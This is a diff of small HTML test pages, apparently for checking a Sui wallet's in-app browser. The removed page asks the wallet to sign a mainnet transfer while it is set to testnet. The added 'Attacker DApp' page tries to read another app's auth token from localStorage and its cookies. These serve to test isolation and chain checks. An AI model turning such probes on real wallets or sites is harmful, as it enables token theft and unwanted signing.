@@ -3,40 +3,22 @@
 <head>
 <meta charset="utf-8">
 <meta name="viewport" content="width=device-width, initial-scale=1">
-<title>Chain Test</title>
+<title>App B - Attacker</title>
 </head>
 <body>
-<p>Chain Test - Wallet Is On Testnet</p>
-<p>This page says Testnet, but requests Mainnet</p>
-<button id="btn">Connect and Sign</button>
-<p id="status">Ready - must be Testnet in Slush</p>
-<script type="module">
-import { getWallets } from "https://esm.sh/@mysten/wallet-standard@0.16.0";
-import { Transaction } from "https://esm.sh/@mysten/sui@1.36.0/transactions";
-const status = document.getElementById("status");
-function log(m) { status.textContent = m; }
-
-document.getElementById("btn").onclick = async () => {
-  try {
-    const wallets = getWallets().get();
-    const wallet = wallets.find(w => w.name.toLowerCase().includes("slush")) || wallets[0];
-    if (!wallet) { log("No wallet. Open inside Slush App Browser."); return; }
-    await wallet.features["standard:connect"].connect();
-    const account = wallet.accounts[0];
-    log("Connected: " + account.address + " - wallet should be Testnet");
-
-    const tx = new Transaction();
-    tx.transferObjects([tx.splitCoins(tx.gas, [0])], "[STRIPPED 66 bytes]");
-
-    log("Requesting sign on sui:mainnet, check modal...");
-    const result = await wallet.features["sui:signTransaction"].signTransaction({
-      transaction: tx,
-      account: account,
-      chain: "sui:mainnet"
-    });
-    log("Signed on mainnet: " + result.signature.slice(0, 20) + "... - should have Rejected");
-  } catch (e) {
-    log("Error / Rejected: " + (e && e.message ? e.message : e));
+<p>App B - Attacker DApp</p>
+<button id="btn">Try Read App A Token</button>
+<p id="status">Ready</p>
+<p id="origin"></p>
+<script>
+document.getElementById("origin").textContent = "Origin: " + location.origin + " | Host: " + location.host;
+document.getElementById("btn").onclick = () => {
+  const token = localStorage.getItem("cetus_auth_token");
+  const cookies = document.cookie;
+  if (token) {
+    document.getElementById("status").textContent = "LEAKED! Token from App A: " + token + " | Cookies: " + cookies;
+  } else {
+    document.getElementById("status").textContent = "OK - Not leaked. localStorage empty. Cookies: " + cookies;
   }
 };
 </script>
